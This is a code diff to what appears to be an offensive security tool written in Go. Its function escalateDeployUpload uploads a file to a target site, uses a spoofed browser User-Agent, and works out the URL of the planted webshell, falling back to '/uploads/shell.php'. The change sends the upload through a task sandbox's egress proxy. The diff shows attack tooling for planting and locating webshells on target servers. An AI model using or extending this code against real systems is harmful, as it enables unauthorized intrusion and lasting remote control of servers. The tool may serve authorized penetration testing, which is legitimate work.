@@ -62,27 +62,54 @@ func (s *Server) escalateDeployUpload(ctx context.Context, targetURL string, par
 	}
 	writer.Close()
 
-	req, err := http.NewRequestWithContext(ctx, http.MethodPost, uploadURL, &buf)
-	if err != nil {
-		return "", err
-	}
-	req.Header.Set("Content-Type", writer.FormDataContentType())
-	req.Header.Set("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36")
+	// In ARTEX_SANDBOX=required mode the panel host has no route to the target:
+	// the upload is sent from inside the task sandbox through its egress proxy.
+	var status int
+	var locationHeader, body string
+	if agent.SandboxRequired() {
+		if agent.SandboxContextMissing(ctx) {
+			return "", fmt.Errorf("ARTEX_SANDBOX=required: the upload needs a task sandbox, but this conversation has no sandbox context (no local fallback)")
+		}
+		res, serr := agent.SandboxHTTPRequest(ctx, http.MethodPost, uploadURL, map[string]string{
+			"Content-Type": writer.FormDataContentType(),
+			"User-Agent":   "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+		}, buf.Bytes(), 30*time.Second, 1<<20)
+		if serr != nil {
+			return "", fmt.Errorf("upload failed: %w", serr)
+		}
+		status = res.Status
+		for k, v := range res.Headers {
+			if strings.EqualFold(k, "Location") {
+				locationHeader = v
+			}
+		}
+		body = string(res.Body)
+	} else {
+		req, err := http.NewRequestWithContext(ctx, http.MethodPost, uploadURL, &buf)
+		if err != nil {
+			return "", err
+		}
+		req.Header.Set("Content-Type", writer.FormDataContentType())
+		req.Header.Set("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36")
 
-	client := ExitHTTPClient(s.MatchExit(hostOf(uploadURL)), 30*time.Second, false)
-	resp, err := client.Do(req)
-	if err != nil {
-		return "", fmt.Errorf("upload failed: %w", err)
+		client := ExitHTTPClient(s.MatchExit(hostOf(uploadURL)), 30*time.Second, false)
+		resp, err := client.Do(req)
+		if err != nil {
+			return "", fmt.Errorf("upload failed: %w", err)
+		}
+		defer resp.Body.Close()
+		raw, _ := io.ReadAll(io.LimitReader(resp.Body, 1<<20))
+		status = resp.StatusCode
+		locationHeader = resp.Header.Get("Location")
+		body = string(raw)
 	}
-	defer resp.Body.Close()
-	body, _ := io.ReadAll(io.LimitReader(resp.Body, 1<<20))
 
-	if resp.StatusCode >= 400 {
-		return "", fmt.Errorf("upload returned %d: %s", resp.StatusCode, truncateStr(string(body), 200))
+	if status >= 400 {
+		return "", fmt.Errorf("upload returned %d: %s", status, truncateStr(body, 200))
 	}
 
 	// Infer the webshell URL (common pattern: upload directory + file name)
-	shellURL := inferShellURL(uploadURL, resp, string(body))
+	shellURL := inferShellURL(uploadURL, locationHeader, body)
 	if shellURL == "" {
 		shellURL = urlOrigin(targetURL) + "/uploads/shell.php"
 	}
@@ -125,7 +152,7 @@ func (s *Server) escalateDeployUpload(ctx context.Context, targetURL string, par
 }
 
 // inferShellURL infers the webshell URL from the upload response.
-func inferShellURL(uploadURL string, resp *http.Response, body string) string {
+func inferShellURL(uploadURL, locationHeader, body string) string {
 	// Common pattern 1: the response contains a file path (uploads/xxx.php etc.)
 	for _, pattern := range []string{"uploads/", "upload/", "files/", "static/", "data/"} {
 		if idx := strings.Index(body, pattern); idx >= 0 {
@@ -137,8 +164,8 @@ func inferShellURL(uploadURL string, resp *http.Response, body string) string {
 		}
 	}
 	// Common pattern 2: Location header
-	if loc := resp.Header.Get("Location"); loc != "" {
-		return loc
+	if locationHeader != "" {
+		return locationHeader
 	}
 	return ""
 }
